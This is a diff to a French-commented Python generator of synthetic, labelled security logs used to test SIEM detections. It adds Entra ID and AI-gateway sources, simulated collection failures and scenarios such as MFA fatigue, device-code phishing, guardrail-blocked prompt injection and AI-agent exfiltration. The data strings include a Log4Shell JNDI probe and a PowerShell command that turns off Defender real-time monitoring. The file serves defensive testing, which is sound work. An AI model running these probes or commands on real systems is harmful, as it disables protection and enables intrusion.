@@ -5,13 +5,15 @@ Le parsing est volontairement laissé à l'Eventhouse (update policy), comme ave
 vraies sources. Chaque événement malveillant porte une vérité terrain (Labels) qui
 sert uniquement à mesurer la qualité des détections, jamais à détecter.
 
-Sources : linux_sshd, nginx_access, windows_security, paloalto
+Sources : linux_sshd, nginx_access, windows_security, paloalto, entra_id, ai_gateway
+Incidents de collecte simulés : source muette, changement de format, retard, doublons, horloge fausse.
 Bibliothèque standard uniquement : le fichier tourne tel quel dans un notebook Fabric.
 """
 
 from __future__ import annotations
 
 import base64
+import hashlib
 import json
 import random
 import uuid
@@ -37,6 +39,9 @@ LEGIT_PATHS = ["/", "/index.html", "/products", "/api/v1/orders", "/static/js/ap
                "/docs/jndi-naming-guide", "/blog/spring-class-module-guide", "/blog/shellshock-lessons-learned"]
 SAAS = [("52.96.10.20", "ms-office365"), ("20.190.159.4", "ms-update"),
         ("142.250.74.110", "google-base"), ("151.101.1.69", "web-browsing"), ("104.16.132.229", "ssl")]
+CLOUD_APPS = ["Microsoft Teams", "Office 365 Exchange Online", "SharePoint Online", "Azure Portal"]
+AI_AGENTS = {"assistant-rh": ["search_policies", "get_leave_balance"], "copilote-support": ["search_tickets", "search_kb"],
+             "agent-achats": ["search_suppliers", "get_invoice"]}
 WORKSTATIONS = [f"10.0.{20 + i // 10}.{30 + 7 * i}" for i in range(30)]
 CVE_PROBES = {
     "CVE-2021-44228": [("url", "/?x=${jndi:ldap://203.0.113.9:1389/a}"),
@@ -55,6 +60,9 @@ class Generator:
         self.r = random.Random(seed)
         self.events: list[dict] = []
         self.attackers: dict[str, str] = {}   # ip -> scénario (alimente le flux CTI simulé)
+        # incidents de collecte : [(source ou "*", début, fin, effet)], effet = "silent" | "format" | "lag"
+        self.incidents: list[tuple[str, datetime, datetime, str]] = []
+        self.duplicate_rate = 0.0             # part des événements livrés deux fois (« au moins une fois »)
 
     # ------------------------------------------------------------------ primitives
     def _ip(self) -> str:
@@ -68,19 +76,31 @@ class Generator:
     def _aid(self, prefix: str) -> str:
         return f"{prefix}-{uuid.UUID(int=self.r.getrandbits(128)).hex[:8]}"
 
-    def _emit(self, ts: datetime, source: str, raw: str, labels: dict | None = None) -> None:
+    def _emit(self, ts: datetime, source: str, raw: str, labels: dict | None = None, collected: datetime | None = None) -> None:
         lag = self.r.uniform(0.5, 6)
-        self.events.append({"CollectedAt": _iso(ts + timedelta(seconds=lag)), "SourceType": source,
-                            "Raw": raw, "Labels": labels or {}, "_ts": ts})
+        for src, start, end, effect in self.incidents:
+            if src in (source, "*") and start <= ts < end:
+                if effect == "silent":
+                    return                                   # agent arrêté : rien n'est envoyé
+                if effect == "format":
+                    raw += f" rt={self.r.uniform(0.01, 0.9):.3f}"   # nouveau log_format, non prévu par le parser
+                if effect == "lag":
+                    lag = self.r.uniform(120, 480)           # file d'attente saturée
+        collected = collected or ts + timedelta(seconds=lag)
+        row = {"CollectedAt": _iso(collected), "SourceType": source, "Raw": raw, "Labels": labels or {}, "_ts": collected}
+        self.events.append(row)
+        if self.duplicate_rate and self.r.random() < self.duplicate_rate:
+            again = collected + timedelta(seconds=self.r.uniform(1, 20))
+            self.events.append(row | {"CollectedAt": _iso(again), "_ts": again})
 
     # ------------------------------------------------------------------ formats bruts
-    def ssh(self, ts, ip, user, ok, host=None, labels=None, invalid=False):
+    def ssh(self, ts, ip, user, ok, host=None, labels=None, invalid=False, collected=None):
         host = host or self.r.choice(LINUX_HOSTS)
         verb = "Accepted" if ok else "Failed"
         inv = "invalid user " if invalid and not ok else ""
         self._emit(ts, "linux_sshd",
                    f"{_iso(ts)} {host} sshd[{self.r.randint(1000, 99999)}]: {verb} password for {inv}{user} "
-                   f"from {ip} port {self.r.randint(30000, 65000)} ssh2", labels)
+                   f"from {ip} port {self.r.randint(30000, 65000)} ssh2", labels, collected)
 
     def nginx(self, ts, ip, url="/", status=200, ua=None, referrer="-", labels=None):
         ua = ua or self.r.choice(LEGIT_UAS)
@@ -88,8 +108,8 @@ class Generator:
                    f'{ip} - - [{_iso(ts)}] "GET {url} HTTP/1.1" {status} {self.r.randint(200, 50000)} '
                    f'"{referrer}" "{ua}"', labels)
 
-    def win(self, ts, event_id, host, data, labels=None):
-        doc = {"TimeCreated": _iso(ts), "EventID": event_id, "Computer": host,
+    def win(self, ts, event_id, host, data, labels=None, clock_error=timedelta(0)):
+        doc = {"TimeCreated": _iso(ts + clock_error), "EventID": event_id, "Computer": host,
                "HostIp": HOST_IP.get(host, ""), "Channel": "Security", "EventData": data}
         self._emit(ts, "windows_security", json.dumps(doc, separators=(",", ":")), labels)
 
@@ -101,6 +121,31 @@ class Generator:
         self._emit(ts, "paloalto",
                    f"{_iso(ts)},{kind},{subtype},{src},{self.r.randint(49152, 65535)},{dst},{dport},{app},tcp,"
                    f"{action},{rule},{sent},{received},fw-edge-01", labels)
+
+    def entra_signin(self, ts, user, ip, country, code="0", app=None, protocol="oAuth2", session=None, labels=None):
+        """SignInLogs, au format des paramètres de diagnostic de Microsoft Entra ID."""
+        doc = {"time": _iso(ts), "category": "SignInLogs", "operationName": "Sign-in activity", "resultType": code,
+               "callerIpAddress": ip, "location": country,
+               "properties": {"userPrincipalName": f"{user}@corp.example", "appDisplayName": app or self.r.choice(CLOUD_APPS),
+                              "authenticationProtocol": protocol, "authenticationRequirement": "multiFactorAuthentication",
+                              "sessionId": session or self._aid("s"), "deviceDetail": {"isCompliant": labels is None}}}
+        self._emit(ts, "entra_id", json.dumps(doc, separators=(",", ":")), labels)
+
+    def entra_consent(self, ts, user, ip, app, permissions, verified, labels=None):
+        doc = {"time": _iso(ts), "category": "AuditLogs", "operationName": "Consent to application", "resultType": "Success",
+               "callerIpAddress": ip, "properties": {
+                   "initiatedBy": {"user": {"userPrincipalName": f"{user}@corp.example"}},
+                   "targetResources": [{"displayName": app, "permissions": permissions, "publisherVerified": verified}]}}
+        self._emit(ts, "entra_id", json.dumps(doc, separators=(",", ":")), labels)
+
+    def ai(self, ts, user, ip, agent, event="prompt", tool="", guardrail="none", action="allow", sent=None, session=None, labels=None):
+        """Journal d'une passerelle d'agents IA : jamais le texte du prompt, seulement son empreinte."""
+        doc = {"ts": _iso(ts), "event": event, "user": user, "src_ip": ip, "agent": agent, "session": session or self._aid("ai"),
+               "model": "llm-interne", "tool": tool, "guardrail": guardrail, "action": action,
+               "tokens_in": self.r.randint(30, 900), "tokens_out": self.r.randint(20, 1200),
+               "bytes_out": self.r.randint(2_000, 200_000) if sent is None else sent,
+               "prompt_sha256": hashlib.sha256(str(self.r.random()).encode()).hexdigest()[:16]}
+        self._emit(ts, "ai_gateway", json.dumps(doc, separators=(",", ":")), labels)
 
     # ------------------------------------------------------------------ activité normale
     def baseline(self, start: datetime, hours: float):
@@ -128,6 +173,23 @@ class Generator:
             for _ in range(int(60 * load)):
                 dst, app = self.r.choice(SAAS)
                 self.pan(at(), self.r.choice(WORKSTATIONS), dst, app)
+            for _ in range(int(35 * load)):
+                u = self.r.choice(LEGIT_USERS)
+                draw = self.r.random()             # fautes de frappe et refus MFA isolés : normaux
+                self.entra_signin(at(), u, HOME_IP[u], "FR" if HOME_IP[u].startswith(("81.", "90.")) else "MA",
+                                  "50126" if draw < 0.04 else "500121" if draw < 0.05 else "0")
+            if h % 5 == 0:                         # un développeur utilise légitimement le code d'appareil (CLI)
+                self.entra_signin(at(), "alex.chen", HOME_IP["alex.chen"], "MA", "0", "Azure CLI", "deviceCode")
+            for _ in range(int(45 * load)):
+                u, agent = self.r.choice(LEGIT_USERS), self.r.choice(list(AI_AGENTS))
+                if self.r.random() < 0.35:
+                    self.ai(at(), u, HOME_IP[u], agent, "tool_call", self.r.choice(AI_AGENTS[agent]))
+                else:
+                    hit = self.r.random() < 0.01   # question maladroite bloquée par le garde-fou
+                    self.ai(at(), u, HOME_IP[u], agent, "prompt", guardrail="prompt_injection" if hit else "none",
+                            action="block" if hit else "allow", sent=0)
+            for _ in range(2):                     # échec local : Windows écrit « - » à la place de l'adresse
+                self.win(at(), 4625, self.r.choice(WIN_HOSTS), {"TargetUserName": self.r.choice(LEGIT_USERS), "LogonType": "2", "IpAddress": "-"})
 
     def noise_parse_errors(self, start: datetime, hours: float, n: int = 40):
         """Lignes réalistes non couvertes par les parsers : alimentent la table parse_errors."""
@@ -217,13 +279,90 @@ class Generator:
             self.pan(at(0.85 + 0.04 * m), victim_ip, c2, "ssl", sent=self.r.randint(80, 220) * 1024 * 1024,
                      labels=tag("10-exfiltration", "T1041"))
 
+    # ------------------------------------------------------------------ attaques récentes : identité, IA, SIEM aveuglé
+    def mfa_fatigue(self, start):
+        """Mot de passe déjà volé : la victime reçoit des demandes MFA jusqu'à en accepter une, puis l'attaquant s'installe."""
+        aid, ip = self._aid("mfa"), self._attacker("mfa_fatigue")
+        user = "priya.sharma"
+        for i in range(12):
+            self.entra_signin(start + timedelta(seconds=i * 45), user, ip, "RU", "500121",
+                              labels=_label(aid, "mfa_fatigue", "03-credential-access", "T1621"))
+        self.entra_signin(start + timedelta(minutes=10), user, ip, "RU", "0", labels=_label(aid, "mfa_fatigue", "04-initial-access", "T1078"))
+        self.entra_consent(start + timedelta(minutes=14), user, ip, "PDF Viewer Pro", "Mail.Read Files.ReadWrite.All offline_access", False,
+                           _label(aid, "mfa_fatigue", "08-persistence", "T1528"))
+
+    def device_code_phishing(self, start):
+        """La victime saisit le code de l'attaquant : le MFA est validé pour lui. La session est ensuite rejouée ailleurs."""
+        aid = self._aid("dc")
+        ip, replay = "2400:3200::" + format(self.r.randint(16, 4095), "x"), self._attacker("device_code_phishing")
+        self.attackers[ip] = "device_code_phishing"
+        user, session = "carlos.silva", self._aid("s")
+        self.entra_signin(start, user, ip, "CN", "0", "Microsoft Office", "deviceCode", session,
+                          _label(aid, "device_code_phishing", "02-initial-access", "T1528"))
+        for i in range(8):
+            self.entra_signin(start + timedelta(minutes=6 + 2 * i), user, replay, "RU", "0", "SharePoint Online", "oAuth2", session,
+                              _label(aid, "device_code_phishing", "08-lateral-movement", "T1550.004"))
+
+    def prompt_injection(self, start):
+        aid, user = self._aid("inj"), "yuki.tanaka"
+        session = self._aid("ai")
+        for i in range(9):
+            self.ai(start + timedelta(seconds=i * 70), user, HOME_IP[user], "assistant-rh", "prompt",
+                    guardrail=self.r.choice(["prompt_injection", "prompt_injection", "jailbreak"]), action="block", sent=0, session=session,
+                    labels=_label(aid, "prompt_injection", "02-initial-access", "AML.T0051"))
+
+    def ai_agent_exfiltration(self, start):
+        """Un agent détourné appelle ses propres outils, autorisés, mais sort cent fois plus de données que d'habitude."""
+        aid, user = self._aid("agt"), "elena.kovac"
+        for i in range(6):
+            self.ai(start + timedelta(seconds=i * 90), user, HOME_IP[user], "agent-achats", "tool_call", "get_invoice",
+                    sent=self.r.randint(12, 30) * 1024 * 1024, labels=_label(aid, "ai_agent_exfiltration", "10-exfiltration", "AML.T0086"))
+
+    def defense_impairment(self, start, host="srv-file-02"):
+        """L'attaquant coupe l'antivirus puis efface le journal de sécurité."""
+        aid = self._aid("def")
+        lab = _label(aid, "defense_impairment", "07-defense-impairment", "T1685")
+        self.win(start, 4688, host, {"SubjectUserName": "svc_backup", "NewProcessName": "powershell.exe",
+                                     "CommandLine": "powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true"}, lab)
+        self.win(start + timedelta(minutes=2), 1102, host, {"SubjectUserName": "svc_backup"}, lab)
+
+    # ------------------------------------------------------------------ cas délicats
+    def late_brute_force(self, start, delay_min=45):
+        """Force brute sur un serveur coupé du réseau : tous les logs arrivent d'un coup, bien après l'attaque."""
+        aid, ip = self._aid("late"), self._attacker("ssh_brute_force_late")
+        lab = _label(aid, "ssh_brute_force_late", "03-credential-access", "T1110")
+        flush = start + timedelta(minutes=delay_min)
+        for i in range(40):
+            self.ssh(start + timedelta(seconds=i * 6), ip, "root", False, "db-prod-01", lab, invalid=True,
+                     collected=flush + timedelta(seconds=i * 0.2))
+        return ip
+
+    def log_forging(self, start, framed="8.8.8.8"):
+        """L'attaquant met une fausse adresse dans le nom d'utilisateur pour faire accuser quelqu'un d'autre."""
+        aid, ip = self._aid("forge"), self._attacker("log_forging")
+        lab = _label(aid, "log_forging", "03-credential-access", "T1110")
+        for i in range(30):
+            self.ssh(start + timedelta(seconds=i * 10), ip, f"root from {framed} port 22 ssh2", False, "bastion-01", lab, invalid=True)
+        return ip
+
+    def wrong_clock(self, start, host="ws-dev-12", hours=3):
+        for i in range(8):
+            u = "alex.chen"
+            self.win(start + timedelta(minutes=2 * i), 4688, host, {"SubjectUserName": u, "TargetUserName": u, "NewProcessName": "chrome.exe",
+                     "CommandLine": "C:\\Program Files\\chrome.exe"}, clock_error=timedelta(hours=hours))
+
     # ------------------------------------------------------------------ jeux complets
     def history(self, end: datetime, hours: int = 24):
-        """Historique : bruit normal + attaques réparties sur la période."""
+        """Historique : bruit normal + attaques et incidents de collecte répartis sur la période."""
         start = end - timedelta(hours=hours)
+        at = lambda f: start + timedelta(hours=hours * f)
+        if hours >= 12:
+            self.duplicate_rate = 0.01
+            self.incidents = [("windows_security", at(0.525), at(0.525) + timedelta(minutes=60), "silent"),
+                              ("nginx_access", at(0.90), at(0.90) + timedelta(minutes=90), "format"),
+                              ("*", at(0.965), at(0.965) + timedelta(minutes=30), "lag")]
         self.baseline(start, hours)
         self.noise_parse_errors(start, hours)
-        at = lambda f: start + timedelta(hours=hours * f)
         for f in (0.10, 0.45, 0.80):
             self.ssh_brute_force(at(f))
         self.ssh_brute_force(at(0.62), success=True)
@@ -232,6 +371,17 @@ class Generator:
         self.cve_attempts(at(0.35))
         for f in (0.30, 0.85):
             self.kill_chain(at(f))
+        self.mfa_fatigue(at(0.15))
+        self.device_code_phishing(at(0.25))
+        self.prompt_injection(at(0.40))
+        self.ai_agent_exfiltration(at(0.50))
+        self.late_brute_force(at(0.575))
+        self.log_forging(at(0.66))
+        self.defense_impairment(at(0.75))
+        self.wrong_clock(at(0.77))
+        # un utilisateur légitime « se connecte » depuis un pays jamais vu : mot de passe volé
+        self.ssh(end - timedelta(minutes=30), "175.45.176.77", "yuki.tanaka", True, "bastion-01",
+                 _label(self._aid("pwd"), "stolen_password", "04-initial-access", "T1078"))
         return self
 
     def rows(self) -> list[dict]:
